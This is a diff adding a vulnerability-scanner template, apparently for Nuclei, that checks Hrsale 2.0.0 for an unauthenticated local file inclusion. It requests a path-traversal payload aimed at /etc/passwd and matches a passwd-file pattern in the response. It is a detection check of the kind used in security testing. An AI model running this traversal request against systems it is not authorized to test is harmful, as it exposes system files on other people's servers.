@@ -1,0 +1,23 @@
+id: hrsale-unauthenticated-lfi
+info:
+  name: Hrsale 2.0.0 - Local File Inclusion
+  severity: high
+  tags:
+  - hrsale
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download?type=files&filename=../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
